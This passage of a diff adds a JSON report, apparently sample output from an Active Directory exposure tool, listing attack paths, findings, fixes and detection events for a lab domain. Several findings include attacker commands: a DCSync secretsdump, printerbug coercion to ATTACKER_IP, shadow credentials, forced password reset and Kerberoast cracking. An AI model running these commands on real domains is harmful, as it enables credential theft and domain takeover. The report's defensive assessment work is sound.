+    ],
+    "modeled": [
+      "group membership",
+      "ACL takeover (GenericAll, GenericWrite, WriteDacl, WriteOwner, Owns, AllExtendedRights, AddKeyCredentialLink, WriteSPN)",
+      "password reset",
+      "add member",
+      "local admin",
+      "sessions",
+      "DCSync",
+      "unconstrained, constrained and resource-based delegation",
+      "SID history",
+      "LAPS and gMSA password readers",
+      "GPOs applied through OU links",
+      "control of an OU and what is inside it",
+      "ADCS ESC1, ESC2, ESC3, ESC4, ESC6, ESC7, ESC8, ESC11, ESC15 (Certipy)"
+    ],
+    "not_modeled": [
+      "Kerberoastable and AS-REP roastable accounts (they need a crackable password; shown separately as \"if cracked\")",
+      "ADCS ESC5, ESC9, ESC10, ESC12, ESC13, ESC14, ESC16",
+      "domain and forest trusts",
+      "GPO security filtering and WMI filters",
+      "credentials outside Active Directory (scripts, shares, vaults)",
+      "sessions not seen at collection time"
+    ]
+  },
+  "if_cracked": {
+    "roastable": 4,
+    "reaching": 3,
+    "after_plan": 1,
+    "accounts": [
+      {
+        "account": "SVC-SCCM@LUXOR.LAB",
+        "how": [
+          "kerberoast"
+        ],
+        "tier0": true,
+        "reaches_target": true,
+        "hops": 0,
+        "route": [],
+        "after_plan": true,
+        "password_set": "2017-05-08",
+        "password_age_days": 3494,
+        "never_expires": true,
+        "rc4": true,
+        "facts": [
+          "password is 9 years old",
+          "never expires",
+          "RC4 allowed"
+        ],
+        "requested_by": "any domain user",
+        "fix": "Remove SVC-SCCM from DOMAIN ADMINS and give it only the rights its service needs (test with the service owner first). Then clear its adminCount, which Active Directory leaves set. Move SVC-SCCM to a group Managed Service Account, or set a random password of 25 or more characters. Remove the SPN if nothing uses it."
+      },
+      {
+        "account": "SVC-REPORTS@LUXOR.LAB",
+        "how": [
+          "kerberoast"
+        ],
+        "tier0": false,
+        "reaches_target": true,
+        "hops": 3,
+        "route": [
+          {
+            "id": "MemberOf:SVC-REPORTS->GPO-EDITORS",
+            "from": "SVC-REPORTS@LUXOR.LAB",
+            "to": "GPO-EDITORS@LUXOR.LAB",
+            "type": "MemberOf",
+            "detail": "member of group",
+            "trust": "observed",
+            "kind": "control",
+            "evidence": [],
+            "fix": "Remove SVC-REPORTS from GPO-EDITORS."
+          },
+          {
+            "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE",
+            "from": "GPO-EDITORS@LUXOR.LAB",
+            "to": "DC SECURITY BASELINE@LUXOR.LAB",
+            "type": "ACL",
+            "detail": "genericwrite → object takeover",
+            "trust": "observed",
+            "kind": "control",
+            "evidence": [],
+            "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE."
+          },
+          {
+            "id": "GPLink:DC SECURITY BASELINE->DC01.LUXOR.LAB",
+            "from": "DC SECURITY BASELINE@LUXOR.LAB",
+            "to": "DC01.LUXOR.LAB",
+            "type": "GPLink",
+            "detail": "GPO linked to DOMAIN CONTROLLERS (OU) applies to it",
+            "trust": "inferred",
+            "kind": "policy",
+            "evidence": [],
+            "fix": "Restrict who can edit DC SECURITY BASELINE, or unlink it from DC01.LUXOR.LAB's OU."
+          }
+        ],
+        "after_plan": false,
+        "password_set": "2020-11-02",
+        "password_age_days": 2220,
+        "never_expires": true,
+        "rc4": null,
+        "facts": [
+          "password is 6 years old",
+          "never expires"
+        ],
+        "requested_by": "any domain user",
+        "fix": "Move SVC-REPORTS to a group Managed Service Account, or set a random password of 25 or more characters. Remove the SPN if nothing uses it."
+      },
+      {
+        "account": "DALIA.ELSAYED@LUXOR.LAB",
+        "how": [
+          "asrep"
+        ],
+        "tier0": false,
+        "reaches_target": true,
+        "hops": 4,
+        "route": [
+          {
+            "id": "MemberOf:DALIA.ELSAYED->DESKTOP TEAM",
+            "from": "DALIA.ELSAYED@LUXOR.LAB",
+            "to": "DESKTOP TEAM@LUXOR.LAB",
+            "type": "MemberOf",
+            "detail": "member of group",
+            "trust": "observed",
+            "kind": "control",
+            "evidence": [],
+            "fix": "Remove DALIA.ELSAYED from DESKTOP TEAM."
+          },
+          {
+            "id": "MemberOf:DESKTOP TEAM->IT-SUPPORT",
+            "from": "DESKTOP TEAM@LUXOR.LAB",
+            "to": "IT-SUPPORT@LUXOR.LAB",
+            "type": "MemberOf",
+            "detail": "member of group",
+            "trust": "observed",
+            "kind": "control",
+            "evidence": [],
+            "fix": "Remove DESKTOP TEAM from IT-SUPPORT."
+          },
+          {
+            "id": "AdminTo:IT-SUPPORT->WS-0042.LUXOR.LAB",
+            "from": "IT-SUPPORT@LUXOR.LAB",
+            "to": "WS-0042.LUXOR.LAB",
+            "type": "AdminTo",
+            "detail": "local administrator",
+            "trust": "observed",
+            "kind": "control",
+            "evidence": [],
+            "fix": "Remove IT-SUPPORT from the local Administrators group on WS-0042.LUXOR.LAB (use Windows LAPS for local admin)."
+          },
+          {
+            "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR",
+            "from": "WS-0042.LUXOR.LAB",
+            "to": "ADM-NOUR@LUXOR.LAB",
+            "type": "HasSession",
+            "detail": "credentials in memory",
+            "trust": "observed",
+            "kind": "control",
+            "evidence": [],
+            "fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems."
+          }
+        ],
+        "after_plan": false,
+        "password_set": "2026-11-26",
+        "password_age_days": 5,
+        "never_expires": false,
+        "rc4": null,
+        "facts": [
+          "password is 5 days old"
+        ],
+        "requested_by": "anyone who can reach a domain controller",
+        "fix": "Turn Kerberos pre-authentication back on for DALIA.ELSAYED, then change its password."
+      },
+      {
+        "account": "SVC-WEB@LUXOR.LAB",
+        "how": [
+          "kerberoast"
+        ],
+        "tier0": false,
+        "reaches_target": false,
+        "hops": null,
+        "route": [],
+        "after_plan": false,
+        "password_set": "2026-06-20",
+        "password_age_days": 164,
+        "never_expires": false,
+        "rc4": false,
+        "facts": [
+          "password is 164 days old",
+          "AES only"
+        ],
+        "requested_by": "any domain user",
+        "fix": "Move SVC-WEB to a group Managed Service Account, or set a random password of 25 or more characters. Remove the SPN if nothing uses it."
+      }
+    ],
+    "users_total": 457,
+    "users_exposed": 64,
+    "users_exposed_if_cracked": 457,
+    "targets": [
+      "Tier-0"
+    ],
+    "as_of": "2026-12-01"
+  },
+  "history": [
+    {
+      "date": "2026-09-01",
+      "users_total": 457,
+      "users_exposed": 457,
+      "percent": 100.0,
+      "findings": 16,
+      "critical": 4,
+      "high": 10,
+      "quick_wins": 3,
+      "crackable": 3,
+      "id": "cbb1d0979a14",
+      "name": "Sample domain, September"
+    },
+    {
+      "date": "2026-12-01",
+      "users_total": 457,
+      "users_exposed": 64,
+      "percent": 14.0,
+      "findings": 16,
+      "critical": 3,
+      "high": 11,
+      "quick_wins": 4,
+      "crackable": 3,
+      "id": "a80640984026",
+      "name": "Sample domain, December"
+    }
+  ],
+  "quick_wins": [
+    "40ec5a932f65",
+    "5568a55eba1b",
+    "f1cd96161420",
+    "755511e51958"
+  ],
+  "status": {
+    "counts": {
+      "open": 16,
+      "in_progress": 0,
+      "fixed": 0,
+      "accepted_risk": 0,
+      "false_positive": 0
+    },
+    "marked_fixed_still_found": [],
+    "verified_fixed": [],
+    "not_in_this_run": [],
+    "tracked": 0
+  },
+  "findings": [
+    {
+      "type": "DCSYNC",
+      "title": "DCSync rights: SVC-BACKUP@LUXOR.LAB",
+      "affected": "SVC-BACKUP@LUXOR.LAB",
+      "severity": "CRITICAL",
+      "description": "Principal holds directory-replication rights (getchanges, getchangesall) on the domain. It can replicate secrets from the DC, including the krbtgt hash, without running code on a Domain Controller.",
+      "evidence": [
+        {
+          "source": "acl",
+          "object": "SVC-BACKUP@LUXOR.LAB → LUXOR.LAB",
+          "detail": "getchanges",
+          "file": "20261201090000_domains.json"
+        },
+        {
+          "source": "acl",
+          "object": "SVC-BACKUP@LUXOR.LAB → LUXOR.LAB",
+          "detail": "getchangesall",
+          "file": "20261201090000_domains.json"
+        }
+      ],
+      "commands": [
+        "impacket-secretsdump LUXOR.LAB/SVC-BACKUP@DC_IP -just-dc",
+        "impacket-secretsdump LUXOR.LAB/SVC-BACKUP@DC_IP -just-dc-user LUXOR\\\\krbtgt"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1003/006/"
+      ],
+      "id": "b4757c3e1515",
+      "confidence": "HIGH",
+      "confidence_reason": "replication ACEs present on the domain object",
+      "rule_id": "DCSYNC",
+      "ease": 1.0,
+      "score": 100,
+      "mitre": [
+        {
+          "id": "T1003.006",
+          "name": "OS Credential Dumping: DCSync"
+        }
+      ],
+      "remediation": [
+        "Remove replication rights (Get-Changes / Get-Changes-All / Get-Changes-In-Filtered-Set) from every principal that is not a Domain Controller or a deliberately Tier-0 group.",
+        "Review the domain root ACL and AdminSDHolder for unexpected grants.",
+        "If abuse is suspected, reset the krbtgt password twice (with replication time between resets)."
+      ],
+      "detection": [
+        "Event 4662 on the domain object with an access GUID of 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2 (DS-Replication-Get-Changes), 1131f6ad-9c07-11d1-f79f-00c04fc2dcd2 (DS-Replication-Get-Changes-All), 89e95b76-444d-4c62-991a-0facbeda640c (DS-Replication-Get-Changes-In-Filtered-Set) from a non-DC account.",
+        "DRSUAPI (DRSGetNCChanges) replication traffic originating from a host that is not a Domain Controller."
+      ],
+      "rel_ids": [
+        "DCSync:SVC-BACKUP->LUXOR.LAB"
+      ],
+      "impact": {
+        "users_cut_off": 14,
+        "users_through": 60,
+        "on_route": true,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 1
+      },
+      "why_critical": "Fixing this alone cuts 14 of 64 exposed users off from Tier-0.",
+      "effort": "Medium",
+      "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.",
+      "effort_rule": "effort.service_account",
+      "fix_options": [
+        {
+          "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.",
+          "effect": "SVC-BACKUP loses only this right: replicate domain secrets (DCSync).",
+          "effort": "Medium",
+          "effort_reason": "SVC-BACKUP is a service account: check nothing it runs needs replication, then remove it.",
+          "users_cut_off": 14,
+          "id": "DCSync:SVC-BACKUP->LUXOR.LAB",
+          "kept": false
+        }
+      ],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "acl",
+          "file": "20261201090000_domains.json",
+          "object": "SVC-BACKUP@LUXOR.LAB → LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1584"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "UNCONSTRAINED_DELEGATION",
+      "title": "Unconstrained delegation: PRINT01.LUXOR.LAB",
+      "affected": "PRINT01.LUXOR.LAB",
+      "severity": "CRITICAL",
+      "description": "Computer 'PRINT01.LUXOR.LAB' is trusted for unconstrained delegation. Coerce a DC to authenticate to it (PrinterBug / PetitPotam) and capture a reusable TGT, including a DC's. Check that this host isn't a domain controller, where the flag is expected.",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "PRINT01.LUXOR.LAB",
+          "detail": "TRUSTED_FOR_DELEGATION=true"
+        }
+      ],
+      "commands": [
+        "# capture tickets on PRINT01.LUXOR.LAB, then coerce a DC:",
+        "python3 printerbug.py DOMAIN/USER:PASS@DC_IP ATTACKER_IP",
+        "impacket-rubeus monitor  # or Rubeus.exe monitor on the host"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1558/"
+      ],
+      "id": "4fd672298325",
+      "confidence": "HIGH",
+      "confidence_reason": "TRUSTED_FOR_DELEGATION flag read directly",
+      "rule_id": "UNCONSTRAINED_DELEGATION",
+      "ease": 0.85,
+      "score": 85,
+      "mitre": [
+        {
+          "id": "T1558",
+          "name": "Steal or Forge Kerberos Tickets"
+        },
+        {
+          "id": "T1187",
+          "name": "Forced Authentication"
+        }
+      ],
+      "remediation": [
+        "Replace unconstrained delegation with constrained delegation or resource-based constrained delegation (RBCD).",
+        "Mark privileged accounts 'Account is sensitive and cannot be delegated' and add them to Protected Users.",
+        "Disable the Print Spooler service on Domain Controllers and mitigate coercion vectors (e.g. EFSRPC/PetitPotam RPC filters)."
+      ],
+      "detection": [
+        "Event 4624 network logons from Domain Controller machine accounts to non-DC hosts.",
+        "Spooler (MS-RPRN) or EFSRPC calls targeting Domain Controllers from member hosts."
+      ],
+      "rel_ids": [
+        "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"
+      ],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 46,
+        "on_route": true,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 1
+      },
+      "why_critical": "On routes to Tier-0 for 46 users; each has another route, so fixing it alone cuts no one off. Combine it with the exposure plan.",
+      "effort": "High",
+      "effort_reason": "Changes delegation on PRINT01.LUXOR.LAB; services that rely on it can break. Plan and test.",
+      "effort_rule": "effort.delegation",
+      "fix_options": [
+        {
+          "fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).",
+          "effect": "PRINT01.LUXOR.LAB loses unconstrained delegation.",
+          "effort": "High",
+          "effort_reason": "Changes delegation on PRINT01.LUXOR.LAB; services that rely on it can break. Plan and test.",
+          "users_cut_off": 0,
+          "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB",
+          "kept": false
+        }
+      ],
+      "keep_alternative": {
+        "keep": "PRINT01.LUXOR.LAB->LUXOR.LAB",
+        "changes": [
+          {
+            "fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.",
+            "effort": "Medium",
+            "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"
+          },
+          {
+            "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.",
+            "effort": "Low",
+            "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"
+          },
+          {
+            "fix": "Remove SERVER-OPS from the local Administrators group on PRINT01.LUXOR.LAB (use Windows LAPS for local admin).",
+            "effort": "Low",
+            "id": "AdminTo:SERVER-OPS->PRINT01.LUXOR.LAB"
+          },
+          {
+            "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.",
+            "effort": "Medium",
+            "id": "DCSync:SVC-BACKUP->LUXOR.LAB"
+          },
+          {
+            "fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.",
+            "effort": "Medium",
+            "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"
+          }
+        ]
+      },
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "PRINT01.LUXOR.LAB"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "ACL_ABUSE",
+      "rule_id": "ACL_ABUSE.genericall",
+      "title": "Full control (genericall): SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB",
+      "affected": "SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB",
+      "severity": "HIGH",
+      "description": "SERVER-OPS@LUXOR.LAB has full control (GenericAll) over APPLICATIONS@LUXOR.LAB. Abusable to pivot toward higher-value objects.",
+      "evidence": [
+        {
+          "source": "acl",
+          "object": "SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB",
+          "detail": "genericall",
+          "file": "20261201090000_ous.json"
+        }
+      ],
+      "commands": [
+        "# take ownership / grant rights over APPLICATIONS, then abuse (targeted kerberoast or shadow creds)",
+        "certipy shadow auto -u USER@LUXOR.LAB -p PASS -account APPLICATIONS"
+      ],
+      "references": [
+        "https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html"
+      ],
+      "id": "5568a55eba1b",
+      "confidence": "HIGH",
+      "confidence_reason": "ACE present in the directory",
+      "ease": 0.95,
+      "score": 71,
+      "mitre": [
+        {
+          "id": "T1098",
+          "name": "Account Manipulation"
+        },
+        {
+          "id": "T1078.002",
+          "name": "Valid Accounts: Domain Accounts"
+        }
+      ],
+      "remediation": [
+        "Remove the excessive ACE from the principal and apply least privilege on the target object.",
+        "Treat any write/owner/control right over Tier-0 objects as Tier-0 itself: restrict it to Tier-0 admins.",
+        "Never grant control rights to broad groups (Everyone, Authenticated Users, Domain Users).",
+        "Audit delegated permissions on OUs and AdminSDHolder on a schedule."
+      ],
+      "detection": [
+        "Event 5136 (directory object modified) on nTSecurityDescriptor, member, servicePrincipalName or msDS-KeyCredentialLink.",
+        "Event 4724 (password reset by another account) and 4738 (user account changed).",
+        "Events 4728 / 4732 / 4756 (member added to a security-enabled group)."
+      ],
+      "rel_ids": [
+        "ACL:genericall:SERVER-OPS->APPLICATIONS"
+      ],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 46,
+        "on_route": true,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 1
+      },
+      "why_critical": "On routes to Tier-0 for 46 users; each has another route, so fixing it alone cuts no one off. Combine it with the exposure plan.",
+      "effort": "Low",
+      "effort_reason": "Remove one permission SERVER-OPS holds on APPLICATIONS; nothing else depends on it.",
+      "effort_rule": "effort.permission",
+      "fix_options": [
+        {
+          "fix": "Remove the GenericAll permission SERVER-OPS holds on APPLICATIONS.",
+          "effect": "SERVER-OPS's 9 members (ADAM.WAHBA, AMIRA.QASIM, BASMA.DARWISH, EMAD.LABIB +5 more) lose only this right: GenericAll over APPLICATIONS.",
+          "effort": "Low",
+          "effort_reason": "Remove one permission SERVER-OPS holds on APPLICATIONS; nothing else depends on it.",
+          "users_cut_off": null,
+          "id": "ACL:genericall:SERVER-OPS->APPLICATIONS",
+          "kept": false
+        }
+      ],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "acl",
+          "file": "20261201090000_ous.json",
+          "object": "SERVER-OPS@LUXOR.LAB → APPLICATIONS@LUXOR.LAB"
+        }
+      ],
+      "quick_win": true,
+      "quick_win_rank": 2,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "ACL_ABUSE",
+      "rule_id": "ACL_ABUSE.forcechangepassword",
+      "title": "Password reset (forcechangepassword): HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB",
+      "affected": "HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB",
+      "severity": "HIGH",
+      "description": "HELPDESK@LUXOR.LAB has password reset (ForceChangePassword) over SVC-BACKUP@LUXOR.LAB. Abusable to pivot toward higher-value objects.",
+      "evidence": [
+        {
+          "source": "acl",
+          "object": "HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB",
+          "detail": "forcechangepassword",
+          "file": "20261201090000_users.json"
+        }
+      ],
+      "commands": [
+        "net rpc password \"SVC-BACKUP\" -U LUXOR.LAB/USER%PASS -S DC_IP"
+      ],
+      "references": [
+        "https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html"
+      ],
+      "id": "40ec5a932f65",
+      "confidence": "HIGH",
+      "confidence_reason": "ACE present in the directory",
+      "ease": 0.95,
+      "score": 71,
+      "mitre": [
+        {
+          "id": "T1098",
+          "name": "Account Manipulation"
+        },
+        {
+          "id": "T1078.002",
+          "name": "Valid Accounts: Domain Accounts"
+        }
+      ],
+      "remediation": [
+        "Remove the excessive ACE from the principal and apply least privilege on the target object.",
+        "Treat any write/owner/control right over Tier-0 objects as Tier-0 itself: restrict it to Tier-0 admins.",
+        "Never grant control rights to broad groups (Everyone, Authenticated Users, Domain Users).",
+        "Audit delegated permissions on OUs and AdminSDHolder on a schedule."
+      ],
+      "detection": [
+        "Event 5136 (directory object modified) on nTSecurityDescriptor, member, servicePrincipalName or msDS-KeyCredentialLink.",
+        "Event 4724 (password reset by another account) and 4738 (user account changed).",
+        "Events 4728 / 4732 / 4756 (member added to a security-enabled group)."
+      ],
+      "rel_ids": [
+        "ForceChangePassword:HELPDESK->SVC-BACKUP"
+      ],
+      "impact": {
+        "users_cut_off": 13,
+        "users_through": 59,
+        "on_route": true,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 1
+      },
+      "why_critical": "Fixing this alone cuts 13 of 64 exposed users off from Tier-0.",
+      "effort": "Low",
+      "effort_reason": "Remove one permission HELPDESK holds on SVC-BACKUP; nothing else depends on it.",
+      "effort_rule": "effort.permission",
+      "fix_options": [
+        {
+          "fix": "Remove the password-reset right HELPDESK holds on SVC-BACKUP.",
+          "effect": "HELPDESK's 14 members (AMIRA.FATHY, BASMA.NAGUIB, DALIA.ABBAS, DALIA.MANSOUR +10 more) lose only this right: reset SVC-BACKUP's password.",
+          "effort": "Low",
+          "effort_reason": "Remove one permission HELPDESK holds on SVC-BACKUP; nothing else depends on it.",
+          "users_cut_off": 13,
+          "id": "ForceChangePassword:HELPDESK->SVC-BACKUP",
+          "kept": false
+        }
+      ],
+      "keep_alternative": {
+        "keep": "HELPDESK@LUXOR.LAB->SVC-BACKUP@LUXOR.LAB",
+        "changes": [
+          {
+            "fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.",
+            "effort": "Medium",
+            "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"
+          },
+          {
+            "fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.",
+            "effort": "Low",
+            "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"
+          },
+          {
+            "fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).",
+            "effort": "High",
+            "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"
+          },
+          {
+            "fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.",
+            "effort": "Medium",
+            "id": "DCSync:SVC-BACKUP->LUXOR.LAB"
+          },
+          {
+            "fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.",
+            "effort": "Medium",
+            "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"
+          }
+        ]
+      },
+      "source": [
+        {
+          "collector": "acl",
+          "file": "20261201090000_users.json",
+          "object": "HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB"
+        }
+      ],
+      "quick_win": true,
+      "quick_win_rank": 1,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "ACL_ABUSE",
+      "rule_id": "ACL_ABUSE.genericwrite",
+      "title": "Property write (genericwrite): HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB",
+      "affected": "HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB",
+      "severity": "HIGH",
+      "description": "HR@LUXOR.LAB has property write (GenericWrite) over SVC-WEB@LUXOR.LAB. Abusable to pivot toward higher-value objects.",
+      "evidence": [
+        {
+          "source": "acl",
+          "object": "HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB",
+          "detail": "genericwrite",
+          "file": "20261201090000_users.json"
+        }
+      ],
+      "commands": [
+        "# take ownership / grant rights over SVC-WEB, then abuse (targeted kerberoast or shadow creds)",
+        "certipy shadow auto -u USER@LUXOR.LAB -p PASS -account SVC-WEB"
+      ],
+      "references": [
+        "https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html"
+      ],
+      "id": "f1cd96161420",
+      "confidence": "HIGH",
+      "confidence_reason": "ACE present in the directory",
+      "ease": 0.95,
+      "score": 71,
+      "mitre": [
+        {
+          "id": "T1098",
+          "name": "Account Manipulation"
+        },
+        {
+          "id": "T1078.002",
+          "name": "Valid Accounts: Domain Accounts"
+        }
+      ],
+      "remediation": [
+        "Remove the excessive ACE from the principal and apply least privilege on the target object.",
+        "Treat any write/owner/control right over Tier-0 objects as Tier-0 itself: restrict it to Tier-0 admins.",
+        "Never grant control rights to broad groups (Everyone, Authenticated Users, Domain Users).",
+        "Audit delegated permissions on OUs and AdminSDHolder on a schedule."
+      ],
+      "detection": [
+        "Event 5136 (directory object modified) on nTSecurityDescriptor, member, servicePrincipalName or msDS-KeyCredentialLink.",
+        "Event 4724 (password reset by another account) and 4738 (user account changed).",
+        "Events 4728 / 4732 / 4756 (member added to a security-enabled group)."
+      ],
+      "rel_ids": [
+        "ACL:genericwrite:HR->SVC-WEB"
+      ],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 1
+      },
+      "why_critical": "Not on any current route to Tier-0; fix it so it can't become one.",
+      "effort": "Low",
+      "effort_reason": "Remove one permission HR holds on SVC-WEB; nothing else depends on it.",
+      "effort_rule": "effort.permission",
+      "fix_options": [
+        {
+          "fix": "Remove the GenericWrite permission HR holds on SVC-WEB.",
+          "effect": "HR's 55 members (ADAM.DARWISH, ADAM.QASIM, AMIRA.DARWISH, AMIRA.HABIB +51 more) lose only this right: GenericWrite over SVC-WEB.",
+          "effort": "Low",
+          "effort_reason": "Remove one permission HR holds on SVC-WEB; nothing else depends on it.",
+          "users_cut_off": null,
+          "id": "ACL:genericwrite:HR->SVC-WEB",
+          "kept": false
+        }
+      ],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "acl",
+          "file": "20261201090000_users.json",
+          "object": "HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB"
+        }
+      ],
+      "quick_win": true,
+      "quick_win_rank": 3,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "KERBEROASTING",
+      "title": "Kerberoastable account: SVC-SCCM@LUXOR.LAB [privileged]",
+      "affected": "SVC-SCCM@LUXOR.LAB",
+      "severity": "CRITICAL",
+      "description": "Service account exposes an SPN, so any authenticated user can request a TGS and crack it offline. This account is a member of a Tier-0 group: cracking it is a direct path to Domain Admin. SPNs: MSSQLSvc/sccm01.luxor.lab:1433",
+      "evidence": [
+        {
+          "source": "bloodhound",
+          "object": "SVC-SCCM@LUXOR.LAB",
+          "detail": "hasSPN=true"
+        },
+        {
+          "source": "bloodhound",
+          "object": "SVC-SCCM@LUXOR.LAB",
+          "detail": "SPN: MSSQLSvc/sccm01.luxor.lab:1433"
+        }
+      ],
+      "commands": [
+        "impacket-GetUserSPNs LUXOR.LAB/USER:PASS -dc-ip DC_IP -request -outputfile kerb.hash",
+        "hashcat -m 13100 kerb.hash wordlist.txt -r rules/best64.rule"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1558/003/"
+      ],
+      "id": "6e7af152a787",
+      "confidence": "HIGH",
+      "confidence_reason": "hasSPN read directly from the directory",
+      "rule_id": "KERBEROASTING",
+      "ease": 0.7,
+      "score": 70,
+      "mitre": [
+        {
+          "id": "T1558.003",
+          "name": "Steal or Forge Kerberos Tickets: Kerberoasting"
+        }
+      ],
+      "remediation": [
+        "Move services to group Managed Service Accounts (gMSA) so passwords are 120+ random characters and rotate automatically.",
+        "Give any remaining service accounts a random password of 25+ characters.",
+        "Enforce AES-only Kerberos encryption (msDS-SupportedEncryptionTypes) and disable RC4 so tickets are far harder to crack.",
+        "Remove service accounts from privileged groups; never put an SPN on a Tier-0 account."
+      ],
+      "detection": [
+        "Event 4769 (Kerberos service ticket requested) with Ticket Encryption Type 0x17 (RC4) for a service account.",
+        "A single account requesting TGS tickets for many SPNs in a short window.",
+        "Deploy a honeypot account with an SPN and alert on any 4769 for it."
+      ],
+      "rel_ids": [],
+      "impact": {
+        "users_cut_off": 0,
+        "users_through": 0,
+        "on_route": false,
+        "users_exposed": 64,
+        "users_total": 457,
+        "relationships": 0,
+        "account_is_target": true,
+        "account_reaches_target": true,
+        "account_hops": null
+      },
+      "why_critical": "SVC-SCCM is itself Tier-0: whoever takes it over is already there.",
+      "effort": "Medium",
+      "effort_reason": "Rotate the service account to a long random password or a gMSA; the app must be updated. May break the service, test first.",
+      "effort_rule": "effort.service_account",
+      "fix_options": [],
+      "keep_alternative": null,
+      "source": [
+        {
+          "collector": "bloodhound",
+          "object": "SVC-SCCM@LUXOR.LAB",
+          "sid": "S-1-5-21-3141592653-2718281828-1618033988-1102"
+        }
+      ],
+      "quick_win": false,
+      "status": "open",
+      "notes": "",
+      "status_changed": ""
+    },
+    {
+      "type": "PASS_THE_HASH",
+      "rule_id": "PASS_THE_HASH.broad_local_admin",
+      "title": "Broad local admin: IT-SUPPORT@LUXOR.LAB on 160 hosts",
+      "affected": "IT-SUPPORT@LUXOR.LAB",
+      "severity": "HIGH",
+      "confidence": "HIGH",
+      "confidence_reason": "AdminTo edges read directly from BloodHound",
+      "description": "IT-SUPPORT@LUXOR.LAB is a local administrator on 160 hosts (e.g. WS-0001.LUXOR.LAB, WS-0002.LUXOR.LAB, WS-0003.LUXOR.LAB, WS-0004.LUXOR.LAB, WS-0005.LUXOR.LAB). Admin rights this wide let one compromised account reach credentials cached across the whole fleet.",
+      "targets": [
+        "WS-0001.LUXOR.LAB",
+        "WS-0002.LUXOR.LAB",
+        "WS-0003.LUXOR.LAB",
+        "WS-0004.LUXOR.LAB",
+        "WS-0005.LUXOR.LAB",
+        "WS-0006.LUXOR.LAB",
+        "WS-0007.LUXOR.LAB",
+        "WS-0008.LUXOR.LAB",
+        "WS-0009.LUXOR.LAB",
+        "WS-0010.LUXOR.LAB",
+        "WS-0011.LUXOR.LAB",
+        "WS-0012.LUXOR.LAB",
+        "WS-0013.LUXOR.LAB",
+        "WS-0014.LUXOR.LAB",
+        "WS-0015.LUXOR.LAB",
+        "WS-0016.LUXOR.LAB",
+        "WS-0017.LUXOR.LAB",
+        "WS-0018.LUXOR.LAB",
+        "WS-0019.LUXOR.LAB",
+        "WS-0020.LUXOR.LAB",
+        "WS-0021.LUXOR.LAB",
+        "WS-0022.LUXOR.LAB",
+        "WS-0023.LUXOR.LAB",
